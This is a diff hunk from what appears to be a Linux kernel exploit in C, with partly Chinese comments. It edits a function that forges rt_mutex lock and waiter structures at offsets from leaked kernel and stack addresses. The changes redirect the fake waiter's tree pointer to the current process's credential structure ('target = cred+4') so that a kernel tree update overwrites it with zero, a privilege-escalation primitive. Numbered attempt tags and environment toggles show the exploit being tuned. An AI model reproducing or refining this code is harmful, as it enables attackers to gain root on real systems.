@@ -2376,28 +2376,28 @@ static void stamp_waiter(void)
         uint64_t _bufa = g_stack_base + 0x3c60UL;
         uint64_t _Xa   = _bufa + 0x30UL;
         uint64_t _lk   = _bufa;
-        *(uint64_t *)(buf + 0x00) = 0;          /* wait_lock            */
-        *(uint64_t *)(buf + 0x10) = _Xa;        /* waiters.rb_root      */
-        *(uint64_t *)(buf + 0x18) = _Xa;        /* waiters.rb_leftmost  */
-        *(uint64_t *)(buf + 0x20) = getenv("G12_MC_OWNER_TASK") ? g_task : 0;   /* A427: mirror 无 owner */
-        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree_entry.pc      */
-        *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right           */
-        *(uint64_t *)(buf + 0x40) = 0;          /* X.rb_left            */
-        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock               */
-        *(uint32_t *)(buf + 0x70) = (uint32_t)(getenv("G12_MC_XPRIO") ? (int)strtol(getenv("G12_MC_XPRIO"), NULL, 0) : 200);   /* ★A427: X.prio > waiter(110) ⇒ requeue=1（写发生） */
-        *(uint64_t *)(buf + 0x80) = g_pc;       /* waiter.tree.pc       */
-        *(uint64_t *)(buf + 0x88) = g_right;    /* waiter.tree.rb_right */
-        *(uint64_t *)(buf + 0x90) = 0;          /* waiter.tree.rb_left  */
-        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.pi_tree.pc    */
-        *(uint64_t *)(buf + 0xa0) = 0;
-        *(uint64_t *)(buf + 0xa8) = 0;
-        { uint64_t _zp = g_text + 0x2462100UL;    /* A260: empty_zero_page+0x100（映射且 state=0 ⇒ ttwu 立即返回）*/
-          *(uint64_t *)(buf + 0xb0) = _zp;        /* waiter.task */
-          *(uint64_t *)(buf + 0x20) = _zp;        /* lk.owner（若非零，[9] 直接跳过 wake）*/
-          *(uint64_t *)(buf + 0x18) = _zp;        /* A261: 若 owner 实际在 lk+0x18，这里也必须是"安全指针" */ }
-        *(uint64_t *)(buf + 0xb8) = _lk;        /* waiter.lock          */
-        *(uint32_t *)(buf + 0xc0) = 110;        /* waiter.prio          */
-        *(uint64_t *)(buf + 0xc8) = 0;          /* deadline             */
+        uint64_t _pc4  = ((uint64_t)g_my_cred + 4ULL - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);  /* A430: target = cred+4 */
+        *(uint64_t *)(buf + 0x00) = 0;          /* wait_lock */
+        *(uint64_t *)(buf + 0x10) = _Xa;        /* waiters.rb_root */
+        *(uint64_t *)(buf + 0x18) = _Xa;        /* waiters.rb_leftmost */
+        *(uint64_t *)(buf + 0x20) = 0;          /* owner = 0 (A427) */
+        *(uint64_t *)(buf + 0x30) = 0;          /* X.tree_entry.pc */
+        *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right */
+        *(uint64_t *)(buf + 0x40) = 0;          /* X.rb_left */
+        *(uint64_t *)(buf + 0x68) = _lk;        /* X.lock */
+        *(uint32_t *)(buf + 0x70) = 200;        /* X.prio > waiter(110) */
+        *(uint64_t *)(buf + 0x78) = 0;          /* X.deadline */
+        /* ★A430: waiter 后移到 buf+0x90，family@0x88 落在 waiter-0x08，不再覆盖 rb_right */
+        *(uint64_t *)(buf + 0x90) = _pc4;       /* waiter.tree.pc */
+        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.tree.rb_right = 0 ⇒ 写 0 */
+        *(uint64_t *)(buf + 0xa0) = 0;          /* waiter.tree.rb_left = 0 */
+        *(uint64_t *)(buf + 0xa8) = 0;          /* waiter.pi_tree.pc */
+        *(uint64_t *)(buf + 0xb0) = 0;
+        *(uint64_t *)(buf + 0xb8) = 0;
+        *(uint64_t *)(buf + 0xc0) = (uint64_t)g_task;   /* waiter.task */
+        *(uint64_t *)(buf + 0xc8) = _lk;        /* waiter.lock */
+        *(uint32_t *)(buf + 0xd0) = 110;        /* waiter.prio */
+        *(uint64_t *)(buf + 0xd8) = 0;          /* deadline */
     }
 
     if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
